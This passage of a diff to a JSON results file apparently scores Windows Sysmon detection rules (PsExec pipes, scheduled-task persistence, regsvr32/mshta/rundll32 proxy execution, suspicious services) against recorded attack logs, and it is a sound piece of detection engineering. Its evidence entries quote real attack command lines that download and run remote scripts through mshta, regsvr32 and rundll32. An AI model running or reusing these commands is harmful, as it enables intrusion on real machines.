+     "records": {
+      "Credential Access/ppl_bypass_ppldump_knowdll_hijack_sysmon_security.evtx": [
+       564590,
+       564591
+      ]
+     }
+    },
+    {
+     "reason": "Normal services.exe activity through EventAggregation.dll",
+     "fires": false,
+     "events": 1,
+     "records": {
+      "Credential Access/ppl_bypass_ppldump_knowdll_hijack_sysmon_security.evtx": [
+       564597
+      ]
+     }
     }
    ],
    "clean": {
@@ -394,6 +1473,1613 @@
     "plain_mapping": {
      "missed": 1,
      "extra": 3
+    }
+   }
+  },
+  {
+   "slug": "psexec-named-pipe",
+   "title": "PsExec-style remote command pipes",
+   "level": "medium",
+   "tactic": "Lateral Movement",
+   "techniques": [
+    "T1021.002",
+    "T1569.002"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     17,
+     18
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 2,
+     "recordings_caught": 2,
+     "events": 9,
+     "events_caught": 9
+    },
+    "holdout": {
+     "recordings": 0,
+     "recordings_caught": 0,
+     "events": 0,
+     "events_caught": 0
+    }
+   },
+   "recordings": [
+    {
+     "path": "Defense Evasion/DE_renamed_psexec_service_sysmon_17_18.evtx",
+     "split": "tune",
+     "sha256": "3b58311891bc80b239da102dec9c462d9c8d07c1f0ba5fedaf2c59e1e4447179",
+     "match": [
+      409647,
+      409648,
+      409649,
+      409650,
+      409651,
+      409652
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/sysmon_privesc_psexec_dwell.evtx",
+     "split": "tune",
+     "sha256": "a79a14dcaac146c06c4d3dc3eb5a6ca1eaf62c93d65f47699a2aa5e88e436223",
+     "match": [
+      549481,
+      549483,
+      549486
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 4736,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 7051,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 23956,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 7120,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 2284,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 4915,
+      "before": 0,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     }
+    },
+    "in_scope": 50062,
+    "before": 0,
+    "after": 0,
+    "noise_before": [],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Defense Evasion/DE_renamed_psexec_service_sysmon_17_18.evtx",
+     "record": 409647,
+     "event_id": 17,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2020-09-27T13:42:01.0926648Z",
+     "fields": {
+      "EventType": "CreatePipe",
+      "Image": "C:\\Windows\\svchost.exe",
+      "PipeName": "\\svchost-MSEDGEWIN10-8116-stdin",
+      "ProcessId": "1120"
+     },
+     "highlight": [
+      "-stdin"
+     ],
+     "note": "PsExec with its service renamed to `svchost`. The name is false but the pipe still ends in `-stdin`."
+    },
+    {
+     "recording": "Privilege Escalation/sysmon_privesc_psexec_dwell.evtx",
+     "record": 549481,
+     "event_id": 17,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2020-12-09T16:52:34.6220419Z",
+     "fields": {
+      "EventType": "CreatePipe",
+      "Image": "C:\\Users\\Public\\psexecprivesc.exe",
+      "PipeName": "\\PSEXESVC",
+      "ProcessId": "13004"
+     },
+     "highlight": [
+      "psexecprivesc.exe",
+      "\\PSEXESVC"
+     ],
+     "note": "A different attack on the same pipe. An exploit creates `PSEXESVC` before the real service does and waits for it to connect."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 9,
+     "elasticsearch": 9,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 3,
+     "elasticsearch": 3,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 0,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "scheduled-task-creation",
+   "title": "Scheduled task that runs a script host, a shell or a hidden file",
+   "level": "medium",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1053.005"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     1
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 4,
+     "recordings_caught": 3,
+     "events": 4,
+     "events_caught": 3
+    },
+    "holdout": {
+     "recordings": 2,
+     "recordings_caught": 2,
+     "events": 3,
+     "events_caught": 3
+    }
+   },
+   "recordings": [
+    {
+     "path": "AutomatedTestingTools/Malware/rundll32_cmd_schtask.evtx",
+     "split": "tune",
+     "sha256": "4ee3de8ac48d973a800666c3e1d757d11eaf9a960e7144db566bb51d903b4b09",
+     "match": [
+      424079
+     ],
+     "miss": {}
+    },
+    {
+     "path": "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx",
+     "split": "holdout",
+     "sha256": "6903dff9f218fa027c704c8c445b74e08b952c8d71be79bd0327f1e792d4aa01",
+     "match": [
+      4086,
+      4090
+     ],
+     "miss": {}
+    },
+    {
+     "path": "AutomatedTestingTools/panache_sysmon_vs_EDRTestingScript.evtx",
+     "split": "tune",
+     "sha256": "9c1371a0632de15095b6ffe2e38991b764d4beaddb1722178e93aa476f83f52f",
+     "match": [],
+     "miss": {
+      "5002": "The task starts calc.exe from System32. Nothing in the action is suspicious, only the test itself is"
+     }
+    },
+    {
+     "path": "Execution/exec_persist_rundll32_mshta_scheduledtask_sysmon_1_3_11.evtx",
+     "split": "tune",
+     "sha256": "fb5679aec77dc45a35902f705b513811dfea0f2f93c9c8503464a20270c3222f",
+     "match": [
+      4129
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/sysmon_exec_from_vss_persistence.evtx",
+     "split": "tune",
+     "sha256": "9abd2bd89115f77f79a96d0ffcc0b1cdb238d2c6d3edcaf24abddc50ee405964",
+     "match": [
+      6195
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/sysmon_1_11_exec_as_system_via_schedtask.evtx",
+     "split": "holdout",
+     "sha256": "6b2ae54c6e3926f62101c2f8f85e7003869de534af1b17d309a0a84298e70edd",
+     "match": [
+      16243
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 2215,
+      "before": 11,
+      "after": 1
+     },
+     "win11-client": {
+      "in_scope": 2246,
+      "before": 9,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 2323,
+      "before": 11,
+      "after": 5
+     },
+     "win2022-ad": {
+      "in_scope": 3759,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 1274,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 2617,
+      "before": 1,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 659,
+      "before": 0,
+      "after": 0
+     }
+    },
+    "in_scope": 15093,
+    "before": 32,
+    "after": 6,
+    "noise_before": [
+     {
+      "source": "schtasks.exe",
+      "count": 32
+     }
+    ],
+    "hits_after": [
+     {
+      "host": "win10-client",
+      "record": 932898,
+      "fields": {
+       "Image": "C:\\Windows\\SysWOW64\\schtasks.exe",
+       "CommandLine": "\"C:\\Windows\\system32\\schtasks.exe\" /Create /TN \"klcp_update\" /XML \"C:\\Users\\user\\AppData\\Local\\Temp\\is-LSRFQ.tmp\\klcp_update_task.xml\" /F",
+       "ParentImage": "C:\\Users\\user\\AppData\\Local\\Temp\\is-GLVF6.tmp\\target.tmp"
+      }
+     },
+     {
+      "host": "win11-client-2023",
+      "record": 437824,
+      "fields": {
+       "Image": "C:\\Windows\\SysWOW64\\schtasks.exe",
+       "CommandLine": "\"C:\\Windows\\system32\\schtasks.exe\" /Create /Xml \"C:\\Windows\\Temp\\.CR.27671\\Avira_Security_Installation.xml\" /F /TN \"Avira_Security_Installation\"",
+       "ParentImage": "C:\\ProgramData\\Avira\\Launcher\\Temp\\deployment72f00b86-91de-4589-8567-e75b35a7f433\\03760df1-bcb4-4d15-a63c-e5d4c1542376\\avira_____laun-finalmigration-alpha.exe"
+      }
+     },
+     {
+      "host": "win11-client-2023",
+      "record": 476140,
+      "fields": {
+       "Image": "C:\\Windows\\SysWOW64\\schtasks.exe",
+       "CommandLine": "\"C:\\Windows\\system32\\schtasks.exe\" /Create /F /TN Avira_Security_Update /XML \"\\\\?\\C:\\Windows\\TEMP\\is-42JEN.tmp\\UpdateFallbackTask.xml\"",
+       "ParentImage": "C:\\Windows\\Temp\\is-G92JK.tmp\\avira_spotlight_setup_laun.tmp"
+      }
+     },
+     {
+      "host": "win11-client-2023",
+      "record": 476912,
+      "fields": {
+       "Image": "C:\\Windows\\SysWOW64\\schtasks.exe",
+       "CommandLine": "\"C:\\Windows\\system32\\schtasks.exe\" /Create /F /TN Avira_Security_Service_SCM_Watchdog /XML \"\\\\?\\C:\\Windows\\TEMP\\is-42JEN.tmp\\WatchdogServiceControlManagerTimeout.xml\"",
+       "ParentImage": "C:\\Windows\\Temp\\is-G92JK.tmp\\avira_spotlight_setup_laun.tmp"
+      }
+     },
+     {
+      "host": "win11-client-2023",
+      "record": 477518,
+      "fields": {
+       "Image": "C:\\Windows\\SysWOW64\\schtasks.exe",
+       "CommandLine": "\"C:\\Windows\\system32\\schtasks.exe\" /Create /F /TN Avira_Security_Systray /XML \"\\\\?\\C:\\Windows\\TEMP\\is-42JEN.tmp\\SystrayAutostart.xml\"",
+       "ParentImage": "C:\\Windows\\Temp\\is-G92JK.tmp\\avira_spotlight_setup_laun.tmp"
+      }
+     },
+     {
+      "host": "win11-client-2023",
+      "record": 497580,
+      "fields": {
+       "Image": "C:\\Windows\\SysWOW64\\schtasks.exe",
+       "CommandLine": "\"C:\\Windows\\system32\\schtasks.exe\" /Create /F /TN Avira_Security_Maintenance /XML \"\\\\?\\C:\\Windows\\TEMP\\is-42JEN.tmp\\MaintenanceTask.xml\"",
+       "ParentImage": "C:\\Windows\\Temp\\is-G92JK.tmp\\avira_spotlight_setup_laun.tmp"
+      }
+     }
+    ]
+   },
+   "false_positive_limit": {
+    "subset": 1,
+    "full": 6
+   },
+   "evidence": [
+    {
+     "recording": "Execution/exec_persist_rundll32_mshta_scheduledtask_sysmon_1_3_11.evtx",
+     "record": 4129,
+     "event_id": 1,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-21T15:32:59.7698258Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "CommandLine": "\"C:\\Windows\\System32\\schtasks.exe\" /Create /sc MINUTE /MO 60 /TN MSOFFICE_ /TR \"mshta.exe https://hotelesms.com/Injection.txt\" /F ",
+      "ParentImage": "C:\\Windows\\System32\\mshta.exe",
+      "User": "IEWIN7\\IEUser"
+     },
+     "highlight": [
+      "mshta.exe https://hotelesms.com/Injection.txt"
+     ],
+     "note": "Every 60 minutes the task downloads a script and runs it. The name `MSOFFICE_` is meant to look like Office."
+    },
+    {
+     "recording": "Execution/sysmon_exec_from_vss_persistence.evtx",
+     "record": 6195,
+     "event_id": 1,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-27T15:12:59.5780708Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\schtasks.exe",
+      "CommandLine": "C:\\Windows\\system32\\schtasks.exe  /create /sc minute /mo 1 /tn \"eyNQLDvUSuvVPg\" /tr \"\\\\?\\GLOBALROOT\\Device\\HarddiskVolumeShadowCopy7\\\\Windows\\Temp\\svhost64.exe\" ",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "NT AUTHORITY\\SYSTEM"
+     },
+     "highlight": [
+      "GLOBALROOT\\Device\\HarddiskVolumeShadowCopy7"
+     ],
+     "note": "The program lives in a volume shadow copy, where a normal file search does not look."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 6,
+     "elasticsearch": 6,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 6,
+     "elasticsearch": 6,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 7,
+     "elasticsearch": 7,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 32,
+     "elasticsearch": 32,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 6,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "script-proxy-execution",
+   "title": "regsvr32, mshta or rundll32 used to run a script",
+   "level": "high",
+   "tactic": "Defense Evasion",
+   "techniques": [
+    "T1218.005",
+    "T1218.010",
+    "T1218.011"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     1
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 13,
+     "recordings_caught": 10,
+     "events": 31,
+     "events_caught": 20
+    },
+    "holdout": {
+     "recordings": 10,
+     "recordings_caught": 5,
+     "events": 31,
+     "events_caught": 6
+    }
+   },
+   "recordings": [
+    {
+     "path": "AutomatedTestingTools/Malware/rundll32_cmd_schtask.evtx",
+     "split": "tune",
+     "sha256": "4ee3de8ac48d973a800666c3e1d757d11eaf9a960e7144db566bb51d903b4b09",
+     "match": [],
+     "miss": {
+      "423994": "A local DLL is started. The rule only covers scripts and remote files",
+      "424081": "A DLL is opened as a control panel item",
+      "424115": "A DLL is opened as a control panel item",
+      "424175": "A local DLL is started. The rule only covers scripts and remote files",
+      "424261": "A local DLL is started. The rule only covers scripts and remote files"
+     }
+    },
+    {
+     "path": "AutomatedTestingTools/Malware/sideloading_uacbypass_rundll32_injection_c2.evtx",
+     "split": "holdout",
+     "sha256": "ead8a4c6c822da22ac98c6f16123090f0eb30955666c63f9acaa0d51561925da",
+     "match": [],
+     "miss": {
+      "417079": "rundll32 without arguments, started only to inject code into it"
+     }
+    },
+    {
+     "path": "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx",
+     "split": "holdout",
+     "sha256": "6903dff9f218fa027c704c8c445b74e08b952c8d71be79bd0327f1e792d4aa01",
+     "match": [
+      4033,
+      4038
+     ],
+     "miss": {
+      "4044": "A local DLL is started. The rule only covers scripts and remote files",
+      "4045": "A local DLL is started. The rule only covers scripts and remote files",
+      "4047": "A local DLL is started. The rule only covers scripts and remote files"
+     }
+    },
+    {
+     "path": "AutomatedTestingTools/panache_sysmon_vs_EDRTestingScript.evtx",
+     "split": "tune",
+     "sha256": "9c1371a0632de15095b6ffe2e38991b764d4beaddb1722178e93aa476f83f52f",
+     "match": [
+      4904,
+      4931,
+      4971,
+      4977
+     ],
+     "miss": {
+      "4967": "A local DLL is started. The rule only covers scripts and remote files",
+      "4968": "A local DLL is started. The rule only covers scripts and remote files"
+     }
+    },
+    {
+     "path": "Credential Access/sysmon_10_11_outlfank_dumpert_and_andrewspecial_memdump.evtx",
+     "split": "holdout",
+     "sha256": "f0d11bf8e186947aaf64c3a57debb1b665f518e2dab13acdaafb30c7e8d262af",
+     "match": [],
+     "miss": {
+      "238378": "A local DLL is started. The rule only covers scripts and remote files"
+     }
+    },
+    {
+     "path": "Credential Access/sysmon_10_1_memdump_comsvcs_minidump.evtx",
+     "split": "holdout",
+     "sha256": "d1bf591cabf7d21f49936150bfaf433da7665211ba3fd00bc806f4912a6f96b4",
+     "match": [],
+     "miss": {
+      "32154": "A memory dump with comsvcs.dll, which has its own rule here"
+     }
+    },
+    {
+     "path": "Defense Evasion/Sysmon 7  Update Session Orchestrator Dll Hijack.evtx",
+     "split": "holdout",
+     "sha256": "7a0c541506770e6ef05e327f600c7fc1d328676058214a0e3a6a82c7d7e8fcdf",
+     "match": [],
+     "miss": {
+      "243512": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243514": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243516": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243520": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243523": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243527": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243532": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243534": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243538": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243540": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243544": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243547": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243550": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243552": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243556": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243558": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243562": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files",
+      "243565": "rundll32 runs a planted DLL by name. The rule only covers scripts and remote files"
+     }
+    },
+    {
+     "path": "Execution/Sysmon_meterpreter_ReflectivePEInjection_to_notepad_.evtx",
+     "split": "holdout",
+     "sha256": "872e959cb691d3e3d3a48068c02c7fb579c2d818a007fbd2831f6616bb8c7082",
+     "match": [],
+     "miss": {
+      "8352": "rundll32 without arguments, started only to inject code into it"
+     }
+    },
+    {
+     "path": "Execution/exec_persist_rundll32_mshta_scheduledtask_sysmon_1_3_11.evtx",
+     "split": "tune",
+     "sha256": "fb5679aec77dc45a35902f705b513811dfea0f2f93c9c8503464a20270c3222f",
+     "match": [
+      4126,
+      4127
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_1_11_lolbin_rundll32_openurl_FileProtocolHandler.evtx",
+     "split": "tune",
+     "sha256": "11150ee64363501f5f5ca7ab359e696a6a7bb51a1c76f5fb182c38682a5e7a07",
+     "match": [
+      16388,
+      16390,
+      16391,
+      16392,
+      16395,
+      16396
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_1_11_lolbin_rundll32_shdocvw_openurl.evtx",
+     "split": "tune",
+     "sha256": "a958cf481c4a9fb6e434dfdd6cad6974e577bad6716926b6ff5b6c6a2acce74c",
+     "match": [
+      16438
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_1_11_lolbin_rundll32_zipfldr_RouteTheCall.evtx",
+     "split": "holdout",
+     "sha256": "03a43d28ce470db4b3a9e40bda8147a7fa254cbf3237ff2219c3c09e8ddb8847",
+     "match": [
+      16443
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_1_7_jscript9_defense_evasion.evtx",
+     "split": "holdout",
+     "sha256": "34588fcca4663a5abf9111b58860d8b0b2b8e0cf67acc61599874daa1edfcc4d",
+     "match": [
+      18851
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_1_lolbin_rundll32_advpack_RegisterOCX.evtx",
+     "split": "tune",
+     "sha256": "6d5b52398a67b36c160ec22db8e027efbc3e40943075d2d79c748931bc8d9982",
+     "match": [
+      16452
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_1_rundll32_pcwutl_LaunchApplication.evtx",
+     "split": "tune",
+     "sha256": "d5f8d2c619562d8dcfc6c68ee51131436e060d036447aae1e88c89518a191f9a",
+     "match": [
+      16507
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_lobin_regsvr32_sct.evtx",
+     "split": "holdout",
+     "sha256": "d6978888a7dead4523c01df417aa7ea6ad2599a5bbf1acd05d89882aac956442",
+     "match": [
+      16792
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/sysmon_1_11_rundll32_cpl_ostap.evtx",
+     "split": "tune",
+     "sha256": "3a343508ea71725bf118a85971840257bbba793d25336993cea73274743c3550",
+     "match": [],
+     "miss": {
+      "4863": "A malicious control panel file from the Downloads folder",
+      "4864": "A malicious control panel file from the Downloads folder"
+     }
+    },
+    {
+     "path": "Execution/sysmon_lolbas_rundll32_zipfldr_routethecall_shell.evtx",
+     "split": "tune",
+     "sha256": "5f83c2a19819cf21098ff7047b52d5ece20303bb95332e4020660da6de9c6050",
+     "match": [
+      10674
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/sysmon_mshta_sharpshooter_stageless_meterpreter.evtx",
+     "split": "tune",
+     "sha256": "a2c396ac66aed02c0e36c6e467db3c3b83a57d003604ca79eb2a33175efcbad1",
+     "match": [
+      7648
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Lateral Movement/LM_DCOM_MSHTA_LethalHTA_Sysmon_3_1.evtx",
+     "split": "tune",
+     "sha256": "155cc5da10cb63a7fb69747c440796be17d1f4230ba24e7cb45423bdd9c368b6",
+     "match": [],
+     "miss": {
+      "17589": "mshta is started remotely through DCOM. The command line says only -Embedding, the script address is not in it"
+     }
+    },
+    {
+     "path": "Lateral Movement/LM_wmi_PoisonHandler_Mr-Un1k0d3r_sysmon_1_13.evtx",
+     "split": "tune",
+     "sha256": "9d10de497c8d7929f262be305547d148bac17e1d4fd72222bfae3855ddf9c93a",
+     "match": [
+      336,
+      340
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Other/maldoc_mshta_via_shellbrowserwind_rundll32.evtx",
+     "split": "tune",
+     "sha256": "fd59102d39891a81ee0e002bec2a855998c57e6439a10608fd9f4b12861e34a5",
+     "match": [
+      556720
+     ],
+     "miss": {
+      "556863": "A local DLL is started. The rule only covers scripts and remote files. It is named .jpg"
+     }
+    },
+    {
+     "path": "Persistence/sysmon_1_persist_bitsjob_SetNotifyCmdLine.evtx",
+     "split": "holdout",
+     "sha256": "f2ac975c8dd1671a66ddbff5d9d59aa76f6577956d8c394970cbe11020837f78",
+     "match": [
+      17287
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "Windows itself uses rundll32 to open a settings page, an Open With window or a maintenance task",
+     "fires": false,
+     "events": 4,
+     "records": {
+      "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx": [
+       4135
+      ],
+      "Defense Evasion/sysmon_13_rdp_settings_tampering.evtx": [
+       5275
+      ],
+      "Persistence/persistence_sysmon_11_13_1_shime_appfix.evtx": [
+       1966541
+      ],
+      "Privilege Escalation/privesc_unquoted_svc_sysmon_1_11.evtx": [
+       27803
+      ]
+     }
+    }
+   ],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 2215,
+      "before": 55,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 2246,
+      "before": 43,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 2323,
+      "before": 112,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 3759,
+      "before": 6,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 1274,
+      "before": 6,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 2617,
+      "before": 30,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 659,
+      "before": 2,
+      "after": 0
+     }
+    },
+    "in_scope": 15093,
+    "before": 254,
+    "after": 0,
+    "noise_before": [
+     {
+      "source": "regsvr32.exe",
+      "count": 160
+     },
+     {
+      "source": "rundll32.exe",
+      "count": 94
+     }
+    ],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Execution/exec_sysmon_lobin_regsvr32_sct.evtx",
+     "record": 16792,
+     "event_id": 1,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-12T18:35:05.1559493Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\regsvr32.exe",
+      "CommandLine": "regsvr32.exe  /u /s /i:http://pastebin.com/raw/H4A4iDTA scrobj.dll",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "IEWIN7\\IEUser"
+     },
+     "highlight": [
+      "/i:http://pastebin.com/raw/H4A4iDTA scrobj.dll"
+     ],
+     "note": "`regsvr32` is meant to register local libraries. Here it downloads a script from Pastebin and `scrobj.dll` runs it."
+    },
+    {
+     "recording": "Execution/exec_persist_rundll32_mshta_scheduledtask_sysmon_1_3_11.evtx",
+     "record": 4126,
+     "event_id": 1,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-21T15:32:57.2862546Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\rundll32.exe",
+      "CommandLine": "rundll32.exe  javascript:\"\\..\\mshtml,RunHTMLApplication \";document.write();h=new%%20ActiveXObject(\"WScript.Shell\").run(\"mshta https://hotelesms.com/talsk.txt\",0,true);",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "IEWIN7\\IEUser"
+     },
+     "highlight": [
+      "javascript:"
+     ],
+     "note": "`rundll32` runs JavaScript, which starts `mshta` with a web address. Both programs are signed by Microsoft."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 26,
+     "elasticsearch": 26,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 66,
+     "elasticsearch": 66,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 254,
+     "elasticsearch": 254,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 26,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "suspicious-service",
+   "title": "Service that runs a command, PsExec or a file from a user folder",
+   "level": "high",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1543.003",
+    "T1569.002"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     13
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 2,
+     "recordings_caught": 2,
+     "events": 2,
+     "events_caught": 2
+    },
+    "holdout": {
+     "recordings": 4,
+     "recordings_caught": 2,
+     "events": 5,
+     "events_caught": 2
+    }
+   },
+   "recordings": [
+    {
+     "path": "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx",
+     "split": "holdout",
+     "sha256": "6903dff9f218fa027c704c8c445b74e08b952c8d71be79bd0327f1e792d4aa01",
+     "match": [],
+     "miss": {
+      "3579": "A service program in C:\\AtomicRedTeam, an unusual folder that is not on the rule's list",
+      "3590": "The same service is changed again, with the same path"
+     }
+    },
+    {
+     "path": "Defense Evasion/DSE_bypass_BYOV_TDL_dummydriver_sysmon_6_7_13.evtx",
+     "split": "holdout",
+     "sha256": "1162521cb06986ddef24bff7c044b05d63f37ea8faeaa6acd8cc2529b05c7618",
+     "match": [],
+     "miss": {
+      "18765": "A vulnerable VirtualBox driver, installed under the normal drivers folder. The path looks legitimate"
+     }
+    },
+    {
+     "path": "Defense Evasion/apt10_jjs_sideloading_prochollowing_persist_as_service_sysmon_1_7_8_13.evtx",
+     "split": "tune",
+     "sha256": "a623b11315eacd9732da5ebeabdb7c72d0f641fdf0ec5d2ec43e360abd13837e",
+     "match": [
+      4860
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Lateral Movement/LM_sysmon_psexec_smb_meterpreter.evtx",
+     "split": "holdout",
+     "sha256": "18ffdda9c24e593d6b1414b6e05c7f7a5dbffb8588a387c165431b61ab52d76f",
+     "match": [
+      9806
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Persistence/persist_valid_account_guest_rid_hijack.evtx",
+     "split": "tune",
+     "sha256": "5f482d8f769d13b4d90cdbfb114924fe3890e78eb1d0a619219e88a99a6f0f6e",
+     "match": [
+      38295
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Privilege Escalation/sysmon_13_1_meterpreter_getsystem_NamedPipeImpersonation.evtx",
+     "split": "holdout",
+     "sha256": "9e1fbb0604db5e559c1f65d51b85c35625f6a43d071598f161dd32f70d597722",
+     "match": [
+      8574
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 216136,
+      "before": 38,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 473881,
+      "before": 77,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 175364,
+      "before": 148,
+      "after": 1
+     },
+     "win2022-ad": {
+      "in_scope": 104542,
+      "before": 43,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 66628,
+      "before": 15,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 104031,
+      "before": 60,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 10929,
+      "before": 1,
+      "after": 0
+     }
+    },
+    "in_scope": 1151511,
+    "before": 382,
+    "after": 1,
+    "noise_before": [
+     {
+      "source": "services.exe",
+      "count": 291
+     },
+     {
+      "source": "instup.exe",
+      "count": 45
+     },
+     {
+      "source": "poqexec.exe",
+      "count": 30
+     },
+     {
+      "source": "officeclicktorun.exe",
+      "count": 7
+     },
+     {
+      "source": "endpointprotection.exe",
+      "count": 2
+     },
+     {
+      "source": "mbamservice.exe",
+      "count": 2
+     },
+     {
+      "source": "avira.optimizerhost.exe",
+      "count": 1
+     },
+     {
+      "source": "procexp.exe",
+      "count": 1
+     }
+    ],
+    "hits_after": [
+     {
